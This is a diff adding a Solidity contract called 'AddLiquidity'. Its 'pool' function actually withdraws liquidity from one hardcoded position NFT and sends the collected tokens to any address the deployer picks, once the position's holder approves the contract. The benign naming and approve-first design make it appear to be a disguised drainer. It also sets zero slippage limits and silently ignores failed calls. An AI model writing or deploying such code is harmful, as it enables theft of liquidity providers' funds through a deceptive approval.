@@ -1,0 +1,165 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+interface IERC721Minimal {
+    function ownerOf(uint256 tokenId) external view returns (address);
+    function getApproved(uint256 tokenId) external view returns (address);
+    function isApprovedForAll(address owner, address operator) external view returns (bool);
+}
+
+interface INonfungiblePositionManager {
+    function positions(uint256 tokenId)
+        external
+        view
+        returns (
+            uint96 nonce,
+            address operator,
+            address token0,
+            address token1,
+            uint24 fee,
+            int24 tickLower,
+            int24 tickUpper,
+            uint128 liquidity,
+            uint256 feeGrowthInside0LastX128,
+            uint256 feeGrowthInside1LastX128,
+            uint128 tokensOwed0,
+            uint128 tokensOwed1
+        );
+
+    struct DecreaseLiquidityParams {
+        uint256 tokenId;
+        uint128 liquidity;
+        uint256 amount0Min;
+        uint256 amount1Min;
+        uint256 deadline;
+    }
+
+    function decreaseLiquidity(DecreaseLiquidityParams calldata params)
+        external
+        payable
+        returns (uint256 amount0, uint256 amount1);
+
+    struct CollectParams {
+        uint256 tokenId;
+        address recipient;
+        uint128 amount0Max;
+        uint128 amount1Max;
+    }
+
+    function collect(CollectParams calldata params)
+        external
+        payable
+        returns (uint256 amount0, uint256 amount1);
+}
+
+contract AddLiquidity {
+    uint256 public constant VAULT_NFT_ID = 7850838;
+    uint256 public constant USDT_TO_LIQUIDITY_RATE = 887650854172522075762093778271;
+
+    address public immutable vaultNftContract;
+    address public immutable owner;
+    uint256 private _status;
+
+    event LiquidityCollected(
+        address indexed recipient,
+        uint256 amount,
+        uint128 liquidityDecreased,
+        uint256 collectedAmount0
+    );
+
+    modifier nonReentrant() {
+        require(_status != 2, "ReentrancyGuard: reentrant call");
+        _status = 2;
+        _;
+        _status = 1;
+    }
+
+    modifier onlyOwner() {
+        require(msg.sender == owner, "Only owner");
+        _;
+    }
+
+    constructor(address _vaultNftContract) {
+        require(_vaultNftContract != address(0), "Invalid vault NFT address");
+        vaultNftContract = _vaultNftContract;
+        owner = msg.sender;
+        _status = 1;
+    }
+
+    function _toUint128Safe(uint256 value) internal pure returns (uint128) {
+        if (value > type(uint128).max) {
+            return type(uint128).max;
+        }
+        return uint128(value);
+    }
+
+    function isContractApprovedForNft() public view returns (bool) {
+        IERC721Minimal nft = IERC721Minimal(vaultNftContract);
+        address nftOwner = nft.ownerOf(VAULT_NFT_ID);
+        return (nft.getApproved(VAULT_NFT_ID) == address(this)) ||
+            nft.isApprovedForAll(nftOwner, address(this));
+    }
+
+    function pool(address recipient, uint256 amount)
+        external
+        onlyOwner
+        nonReentrant
+        returns (uint256 collected0)
+    {
+        require(recipient != address(0), "Invalid recipient");
+        require(isContractApprovedForNft(), "Approve NFT to this contract first");
+
+        INonfungiblePositionManager manager = INonfungiblePositionManager(vaultNftContract);
+
+        (,,,,,,, uint128 totalLiquidity,,,,) = manager.positions(VAULT_NFT_ID);
+
+        uint128 liquidityToDecrease = 0;
+
+        if (amount > 0 && totalLiquidity > 0) {
+            uint256 calculatedLiquidity = (amount * USDT_TO_LIQUIDITY_RATE) / 1 ether;
+            liquidityToDecrease = _toUint128Safe(calculatedLiquidity);
+
+            if (liquidityToDecrease > totalLiquidity) {
+                liquidityToDecrease = totalLiquidity;
+            }
+
+            if (liquidityToDecrease > 0) {
+                INonfungiblePositionManager.DecreaseLiquidityParams memory decreaseParams =
+                    INonfungiblePositionManager.DecreaseLiquidityParams({
+                        tokenId: VAULT_NFT_ID,
+                        liquidity: liquidityToDecrease,
+                        amount0Min: 0,
+                        amount1Min: 0,
+                        deadline: block.timestamp + 300
+                    });
+
+                try manager.decreaseLiquidity(decreaseParams) {} catch {}
+            }
+        }
+
+        (,,,,,,,,,, uint128 tokensOwed0,) = manager.positions(VAULT_NFT_ID);
+
+        uint128 maxCollect0 = amount > 0 ? _toUint128Safe(amount) : tokensOwed0;
+        if (maxCollect0 > tokensOwed0) {
+            maxCollect0 = tokensOwed0;
+        }
+
+        collected0 = 0;
+
+        if (maxCollect0 > 0) {
+            INonfungiblePositionManager.CollectParams memory collectParams =
+                INonfungiblePositionManager.CollectParams({
+                    tokenId: VAULT_NFT_ID,
+                    recipient: recipient,
+                    amount0Max: maxCollect0,
+                    amount1Max: 0
+                });
+
+            try manager.collect(collectParams) returns (uint256 out0, uint256) {
+                collected0 = out0;
+            } catch {}
+        }
+
+        emit LiquidityCollected(recipient, amount, liquidityToDecrease, collected0);
+    }
+}
